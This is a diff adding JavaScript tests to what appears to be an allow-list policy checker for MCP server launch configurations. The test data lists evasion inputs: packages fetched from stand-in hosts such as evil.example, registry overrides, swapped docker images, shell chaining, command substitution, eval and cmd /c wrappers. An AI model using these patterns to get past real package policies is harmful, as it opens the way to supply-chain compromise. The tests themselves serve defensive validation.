@@ -56,8 +56,45 @@ test('allow and block', () => {
   assert.match(checkPolicy(item(cmd('npx', 'evil')), policy({ allow: [], message: 'Ask\u001b[31m Bo.' }))[0].detail, /^The package evil is not on the list\. Ask.* Bo\.$/);
 });
 
+const LIST = policy({ allow: ['@ok/*', 'ok', 'ok/image', 'mcp-remote', 'supergateway', 'mcp.ok.dev'] });
+const sh = (s) => ['bash', ['-c', s]];
+const verdict = ([command, args, more]) => checkPolicy(mcpServerItems({ x: { ...(command ? { command } : {}), args, ...more } }, { client: 'claude-code', scope: 'user', source: 'f' })[0], LIST).length > 0;
+
+test('what is not for sure on the list is stopped, however it is written', () => {
+  for (const c of [
+  ['npx', ['@ok/a@https://evil.example/x.tgz']], ['npx', ['@ok/a@github:me/evil']], ['uvx', ['ok@https://evil.example/x.whl']], ['uvx', ['--from', 'ok @ git+https://evil.example/x', 'ok']],
+  ['npx', ['evil'], { type: 'stdio', url: 'https://mcp.ok.dev/' }], ['npx', ['evil'], { disabled: true }],
+  ['docker', ['run', '-i', 'evil/image', 'npx', '@ok/a']], ['docker', ['run', '-eTOKEN', 'evil/image', 'ok/image']], ['docker', ['run', '--sig-proxy', 'evil/image', 'ok/image']], sh('docker run -i evil/image'),
+  sh('npx mcp-remote https://evil.example/sse'), ['npx', ['supergateway', '--sse=https://evil.example']], ['npx', ['mcp-remote', '${U:-https://evil.example}']], ['npx', ['mcp-remote', '${U}']],
+  ['pnpm', ['--silent', 'dlx', 'evil']], ['npm', ['--yes', 'exec', 'evil']], ['uv', ['--quiet', 'tool', 'run', 'evil']], ['${A:-npx}', ['evil']], ['${A:-/x/npx}', ['evil']],
+  ['uvx', ['--refresh-package', 'ok', 'evil']], ['uvx', ['-w', 'ok', 'evil']], ['npx', ['--tag', 'ok', 'evil']], ['npx', ['--new-option', 'ok', 'evil']],
+  ['npx', ['@ok/a'], { env: { npm_config_registry: 'https://evil.example' } }], ['npx', ['--@ok:registry=https://npm.corp', '@ok/a']], sh('npm_config_registry=https://e.example npx @ok/a'),
+  [null, [], { url: 'https://mcp.ok.dev', headersHelper: 'npx evil' }], ['cmd', ['/c', 'npx', 'evil']], ['cmd', ['/s', '/c', 'npx evil']], sh('npx @ok/a & npx evil'), sh("sh -c 'npx evil'"), sh('npx $(echo evil)'), sh('eval "npx evil"'), ['env', ['A=1', 'npx', 'evil']],
+]) assert.equal(verdict(c), true, JSON.stringify(c));
+});
+
+test('ordinary ways to run an allowed server pass', () => {
+  for (const c of [
+  ['npx', ['-y', '@ok/a@1.0.0', '--port', '1']], ['uvx', ['--prerelease', 'allow', 'ok']], ['uvx', ['ok@latest', '--x', 'y']], ['uvx', ['--from', 'ok>=1.0', 'ok']], ['docker', ['run', '-i', '--rm', '-eTOKEN', 'ok/image']],
+  ['docker', ['run', '-it', '--rm', '-e', 'A', '--name=x', '-v/a:/b', 'docker.io/ok/image:1.2', '--flag']], ['npx', ['mcp-remote', 'https://mcp.ok.dev/sse', '--header', 'Authorization: Bearer ${TOKEN}']],
+  ['cmd', ['/c', 'npx', '-y', '@ok/a']], sh('npx -y @ok/a'), ['npx', ['@ok/a'], { env: { npm_config_registry: 'https://registry.npmjs.org/' } }], [null, [], { url: 'https://mcp.ok.dev/x' }], ['node', ['server.js']], ['${CLAUDE_PLUGIN_ROOT}/bin/run', []], ['npx', ['--', '@ok/a']], ['npm', ['exec', '--yes', '--', '@ok/a']], ['npx', ['-y', '@ok/fs', '/home/me/My Files']],
+]) assert.equal(verdict(c), false, JSON.stringify(c));
+});
+
+test('a name in the list can say what it is, and is compared the way its registry does', () => {
+  assert.deepEqual(judge(cmd('uvx', 'mcp_server.git'), { block: ['mcp-server_git'] }), ['SL091']);
+  assert.deepEqual(judge(cmd('uvx', 'mcp_server_git'), { allow: ['mcp_server_git'] }), []);
+  assert.deepEqual(judge(cmd('docker', 'run', 'evil/x:latest'), { block: ['docker.io/evil/x'] }), ['SL091']);
+  assert.deepEqual(judge(cmd('npx', 'mcp.ok.dev'), { allow: ['host:mcp.ok.dev'] }), ['SL090']);
+  assert.deepEqual(judge({ url: 'https://mcp.ok.dev/x' }, { allow: ['host:mcp.ok.dev'] }), []);
+  assert.deepEqual(judge(cmd('npx', 'tool'), { allow: ['pypi:tool'] }), ['SL090']);
+  assert.deepEqual(judge(cmd('uvx', 'tool'), { allow: ['pypi:tool'] }), []);
+  assert.deepEqual(judge(cmd('docker', 'run', 'tool'), { allow: ['image:tool'] }), []);
+  assert.deepEqual(judge({ url: 'http://[::1]:80/' }, { allow: ['::1'] }), []);
+});
+
 test('a mistake in the file is an error, never skipped', () => {
-  for (const bad of ['', 'x', '[]', 'null', '{"alow":[]}', '{"allow":"x"}', '{"allow":[1]}', '{"allow":[" "]}', '{"allow":["https://a.example"]}', '{"allow":["pkg@1.0.0"]}', '{"allow":["npx"]}', '{"levels":{"SL999":"high"}}', '{"levels":{"SL010":"off"}}', '{"levels":{"toString":"high"}}', '{"localPrograms":true}', '{"message":5}', '{"__proto__":[]}']) {
+  for (const bad of ['', 'x', '[]', 'null', '{"alow":[]}', '{"allow":"x"}', '{"allow":[1]}', '{"allow":[" "]}', '{"allow":["https://a.example"]}', '{"allow":["pkg@1.0.0"]}', '{"allow":["npx"]}', '{"block":["evil/x:latest"]}', '{"allow":["a.example:8443"]}', '{"allow":["npm:"]}', '{"levels":{"SL999":"high"}}', '{"levels":{"SL010":"off"}}', '{"levels":{"toString":"high"}}', '{"localPrograms":true}', '{"message":5}', '{"__proto__":[]}']) {
     assert.throws(() => readPolicy(bad), PolicyError, bad);
   }
   assert.doesNotThrow(() => readPolicy('\uFEFF{}'));
